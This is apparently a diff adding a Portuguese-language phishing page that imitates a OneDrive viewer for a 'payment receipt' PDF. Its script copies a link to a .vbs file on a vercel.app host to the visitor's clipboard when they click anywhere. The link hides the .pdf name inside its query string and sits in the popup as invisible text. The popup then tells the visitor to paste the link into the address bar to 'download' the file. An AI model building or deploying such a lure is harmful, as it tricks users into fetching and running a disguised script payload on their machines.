@@ -1,0 +1,234 @@
+
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Visualização de Arquivo</title>
+  <style>
+    :root {
+      --azul: #0078d4;
+      --azul-escuro: #005fa3;
+      --cinza-fundo: #f3f6fb;
+      --branco: #ffffff;
+      --cinza-texto: #555;
+      --verde: #28a745;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: 'Segoe UI', sans-serif;
+      background-color: var(--cinza-fundo);
+      color: var(--cinza-texto);
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      cursor: pointer;
+    }
+
+    header {
+      background-color: var(--azul);
+      color: white;
+      padding: 1rem 2rem;
+      display: flex;
+      align-items: center;
+    }
+
+    header h1 {
+      font-size: 1.4rem;
+      margin-left: 0.5rem;
+    }
+
+    main {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 2rem;
+    }
+
+    .file-viewer {
+      text-align: center;
+      background-color: var(--branco);
+      padding: 3rem;
+      border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+      max-width: 500px;
+      width: 100%;
+      pointer-events: none;
+    }
+
+    .file-icon {
+      font-size: 5rem;
+      color: #888;
+      margin-bottom: 1rem;
+    }
+
+    .file-name {
+      font-size: 1.3rem;
+      font-weight: 600;
+      margin-bottom: 1rem;
+    }
+
+    .file-message {
+      font-size: 1rem;
+      color: #666;
+      margin-bottom: 2rem;
+    }
+
+    .download-button {
+      background-color: var(--azul);
+      color: white;
+      border: none;
+      padding: 0.7rem 1.5rem;
+      font-size: 1rem;
+      border-radius: 5px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+      pointer-events: auto;
+    }
+
+    .download-button:hover {
+      background-color: var(--azul-escuro);
+    }
+
+    /* Popup/modal */
+    .popup {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: var(--branco);
+      border-radius: 12px;
+      padding: 2rem;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+      text-align: center;
+      width: 90%;
+      max-width: 420px;
+      z-index: 1000;
+      display: none;
+      animation: fadeIn 0.3s ease-in-out;
+    }
+
+    .popup h2 {
+      margin-bottom: 1rem;
+      color: var(--azul);
+    }
+
+    .popup p {
+      margin-bottom: 1.2rem;
+      font-size: 1rem;
+      line-height: 1.5;
+    }
+
+    .popup .hidden-link {
+      color: transparent;
+      font-size: 0.01px;
+    }
+
+    .arrow {
+      position: fixed;
+      top: 10px;
+      left: 50%;
+      transform: translateX(-50%);
+      font-size: 2rem;
+      color: var(--azul);
+      animation: bounce 1.5s infinite;
+      z-index: 1001;
+      display: none;
+    }
+
+    @keyframes bounce {
+      0%, 100% {
+        transform: translateX(-50%) translateY(0);
+      }
+      50% {
+        transform: translateX(-50%) translateY(-10px);
+      }
+    }
+
+    #overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(0, 0, 0, 0.4);
+      display: none;
+      z-index: 999;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translate(-50%, -60%); }
+      to { opacity: 1; transform: translate(-50%, -50%); }
+    }
+
+    @media (max-width: 600px) {
+      .file-viewer {
+        padding: 2rem 1.5rem;
+      }
+    }
+  </style>
+</head>
+<body onclick="mostrarInstrucoes()">
+
+  <header>
+    
+    <h1>OneDrive</h1>
+  </header>
+
+  <main>
+    <div class="file-viewer">
+      <div class="file-icon">📄</div>
+      <div class="file-name">Comprovante-de-Pagamento.pdf</div>
+      <div class="file-message">
+        Este arquivo não pode ser visualizado diretamente.<br><br>
+        Clique em qualquer lugar da página para continuar.
+      </div>
+      <button class="download-button">Copiar Link</button>
+    </div>
+  </main>
+
+  <!-- Pop-up -->
+  <div id="overlay"></div>
+  <div class="popup" id="popup">
+    <h2>Link copiado com sucesso!</h2>
+    <p>
+      Agora cole o link copiado na <strong>barra de endereços</strong> do seu navegador e pressione <strong>Enter</strong> para iniciar o download.
+    </p>
+    <p class="hidden-link" id="linkCopiado">https://exemplo.com/Comprovante-de-Pagamento.vbs</p>
+  </div>
+
+  <!-- Seta -->
+  <div class="arrow" id="seta">👆</div>
+
+  <script>
+    function mostrarInstrucoes() {
+      const link = "http://privacy-58248-com.vercel.app/Comprovante-de-Pagamento.vbs?id=49Comprovante-de-Pagamento.pdf21842921742193819Comprovante-de-Pagamento.pdf28392174239298329839"; // substitua aqui
+      const popup = document.getElementById("popup");
+      const overlay = document.getElementById("overlay");
+      const arrow = document.getElementById("seta");
+      const hiddenLink = document.getElementById("linkCopiado");
+
+      // Copiar para área de transferência
+      navigator.clipboard.writeText(link).then(() => {
+        popup.style.display = "block";
+        overlay.style.display = "block";
+        arrow.style.display = "block";
+        hiddenLink.textContent = link;
+      }).catch(() => {
+        alert("Erro ao copiar o link.");
+      });
+
+      // Impede múltiplas execuções
+      document.body.onclick = null;
+    }
+  </script>
+
+</body>
+</html>
